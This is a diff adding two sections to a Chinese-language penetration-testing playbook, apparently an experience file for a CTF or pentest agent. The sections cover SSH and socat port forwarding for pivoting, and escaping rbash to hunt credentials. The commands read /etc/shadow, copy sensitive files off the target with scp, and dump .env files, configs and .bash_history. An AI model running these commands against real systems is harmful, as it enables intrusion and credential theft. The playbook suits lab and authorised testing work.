@@ -77,3 +77,53 @@ find /etc/cron* -writable 2>/dev/null
 ### 3. 验证判据 (Oracle)
 - 发现属主为 root 但包含可写脚本的定时任务，或发现仅监听本地的未鉴权管理服务。
 
+---
+
+## 本地端口转发与两层跳板隧道 (Tunneling & Pivoting) <a id="tunneling-pivoting"></a>
+`[ExpeL Confidence: 3 | Hits: 1]`
+
+### 1. 适用场景与时序
+- **两层攻防拓扑时序**：先突破第一层靶机获得普通 Shell ➔ 本地枚举（`ss -tlpn`）发现私有服务仅监听在内部 `127.0.0.1:INTERNAL_PORT` ➔ 打通 SSH 隧道或 socat 端口转发 ➔ 将目标内网端口映射至攻击机本地 ➔ 针对映射端口启动第二层漏洞分析（如二进制逆向或 BOF 利用）；
+- 需要将远端回环端口安全打通至本地，保持两层上下文清晰隔离。
+
+### 2. 标准排查作业流 (SOP)
+```bash
+# 1. SSH 本地端口转发 (-L): 将远程 127.0.0.1:REMOTE_PORT 映射到本地 LOCAL_PORT
+# 攻击机执行（推荐），避免在靶机上残留监听进程：
+ssh -L LOCAL_PORT:127.0.0.1:REMOTE_PORT user@TARGET_IP -N -f
+
+# 2. Socat 单向/双向端口转发 (在已拿下的靶机上执行，无需 SSH 认证):
+# 远端监听转发：将靶机内部 127.0.0.1:TARGET_PORT 暴露给外部攻击机访问
+socat TCP-LISTEN:EXPOSED_PORT,fork TCP:127.0.0.1:TARGET_PORT &
+
+# 3. 验证本地/暴露端口连通性
+nc -zv 127.0.0.1 LOCAL_PORT
+```
+
+---
+
+## 受限 Shell 逃逸与凭据猎杀 (Restricted Shell & Credential Hunt) <a id="rbash-credentials"></a>
+`[ExpeL Confidence: 3 | Hits: 1]`
+
+### 1. 适用场景
+- 登录后被限制在 `rbash` 等沙箱中，缺乏常用解释器或无法更改目录/PATH；
+- 需进一步提权或横向移动，猎杀本地配置文件与环境变量中的明文密钥。
+
+### 2. 标准排查作业流 (SOP)
+```bash
+# 1. SSH 原生指令绕过 rbash (在子进程 shell 启动前由 sshd 执行):
+ssh user@TARGET_IP -t "/bin/bash"
+ssh user@TARGET_IP "cat /etc/shadow"
+scp user@TARGET_IP:/path/to/sensitive/file .
+
+# 2. 定向扫描敏感凭据与配置文件
+find / -name ".env" -o -name "*.conf" -o -name "*.ini" -o -name "config*.php" 2>/dev/null
+find /home -name ".bash_history" -exec cat {} + 2>/dev/null
+
+# 3. 检查环境变量与特权能力位
+env
+getcap -r / 2>/dev/null
+```
+
+
+
